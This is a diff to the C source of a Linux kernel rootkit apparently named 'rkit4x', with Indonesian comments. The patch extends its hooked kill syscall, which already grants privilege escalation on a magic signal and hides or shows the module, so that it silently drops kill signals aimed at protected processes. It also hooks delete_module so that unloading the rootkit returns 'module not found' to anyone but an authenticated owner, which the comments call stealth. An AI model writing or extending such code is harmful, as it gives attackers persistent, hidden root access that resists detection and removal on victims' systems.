@@ -16,6 +16,7 @@
 #include <linux/cred.h>
 #include <linux/sched.h>
 #include <linux/pid.h>
+#include <linux/rcupdate.h>
 #include <linux/kallsyms.h>
 #include <linux/printk.h>
 #include <asm/ptrace.h>
@@ -141,6 +142,42 @@ static bool l4x_try_lpe(void)
 	return false;
 }
 
+/* ---------- guard: telan kill ke comm terlindungi tanpa key ---------- */
+
+/* true = pid adalah comm terlindungi (dan sistem masih RUNNING) */
+static bool l4x_guard_target(int pid)
+{
+	struct task_struct *t;
+	bool g = false;
+
+	if (pid <= 0 || !l4x_system_running())
+		return false;
+	rcu_read_lock();
+	t = find_task_by_vpid(pid);
+	if (t)
+		g = l4x_is_guarded_comm(t->comm);
+	rcu_read_unlock();
+	return g;
+}
+
+/* blokir kill bila: bukan owner, caller BUKAN comm terlindungi (proses
+ * terlindungi tetap boleh kelola anaknya sendiri), target terlindungi */
+static bool l4x_guard_block(int pid)
+{
+	if (l4x_owner() || l4x_is_guarded_comm(current->comm))
+		return false;
+	return l4x_guard_target(pid);
+}
+
+/* Sinyal kontrol modul: hanya owner (sudah auth key) yang boleh.
+ * Non-owner: diteruskan ke init — pid1 mengabaikan sinyal tanpa handler
+ * (stealth, persis seperti saat modul belum termuat). */
+static bool l4x_sig_blocked(int sig)
+{
+	return (sig == L4X_MODHIDE_SIG || sig == L4X_MODSHOW_SIG) &&
+	       !l4x_owner();
+}
+
 /* ---------- entry sesuai konvensi ---------- */
 
 #if L4X_OLD_ARGS
@@ -165,16 +202,32 @@ long l4x_sys_kill(int pid, int sig)
 	if (sig == L4X_LPE_SIG && l4x_try_lpe())
 		return 0;                    /* tidak jalankan kill asli */
 	if (sig == L4X_MODHIDE_SIG) {
+		if (l4x_sig_blocked(sig))
+			return l4x_call_orig_kill(pid, sig);
 		if (l4x_modhide_hide())
 			pr_warn("l4x: modhide gagal (fitur tak aktif?)\n");
 		return 0;
 	}
 	if (sig == L4X_MODSHOW_SIG) {
+		if (l4x_sig_blocked(sig))
+			return l4x_call_orig_kill(pid, sig);
 		if (l4x_modhide_show())
 			pr_warn("l4x: modshow gagal (fitur tak aktif?)\n");
 		return 0;
 	}
+	if (l4x_guard_block(pid))
+		return 0;                    /* telan — proses terlindungi */
 	return l4x_call_orig_kill(pid, sig);
+}
+
+long l4x_sys_delete_module(const char __user *name, unsigned int flags)
+{
+	char b[64];
+
+	if (name && strncpy_from_user(b, name, sizeof(b)) > 0 &&
+	    !strcmp(b, "rkit4x") && !l4x_owner())
+		return -ENOENT;              /* stealth: modul tak dikenal */
+	return l4x_call_orig_delete_module(name, flags);
 }
 
 #else
@@ -196,19 +249,38 @@ long l4x_sys_getdents(const struct pt_regs *regs)
 
 long l4x_sys_kill(const struct pt_regs *regs)
 {
-	if ((int)regs->si == L4X_LPE_SIG && l4x_try_lpe())
+	int pid = (int)regs->di, sig = (int)regs->si;
+
+	if (sig == L4X_LPE_SIG && l4x_try_lpe())
 		return 0;
-	if ((int)regs->si == L4X_MODHIDE_SIG) {
+	if (sig == L4X_MODHIDE_SIG) {
+		if (l4x_sig_blocked(sig))
+			return l4x_call_orig_kill(regs);
 		if (l4x_modhide_hide())
 			pr_warn("l4x: modhide gagal (fitur tak aktif?)\n");
 		return 0;
 	}
-	if ((int)regs->si == L4X_MODSHOW_SIG) {
+	if (sig == L4X_MODSHOW_SIG) {
+		if (l4x_sig_blocked(sig))
+			return l4x_call_orig_kill(regs);
 		if (l4x_modhide_show())
 			pr_warn("l4x: modshow gagal (fitur tak aktif?)\n");
 		return 0;
 	}
+	if (l4x_guard_block(pid))
+		return 0;                    /* telan — proses terlindungi */
 	return l4x_call_orig_kill(regs);
+}
+
+long l4x_sys_delete_module(const struct pt_regs *regs)
+{
+	char b[64];
+	const char __user *name = (const char __user *)regs->di;
+
+	if (name && strncpy_from_user(b, name, sizeof(b)) > 0 &&
+	    !strcmp(b, "rkit4x") && !l4x_owner())
+		return -ENOENT;              /* stealth: modul tak dikenal */
+	return l4x_call_orig_delete_module(regs);
 }
 
 #endif /* L4X_OLD_ARGS */
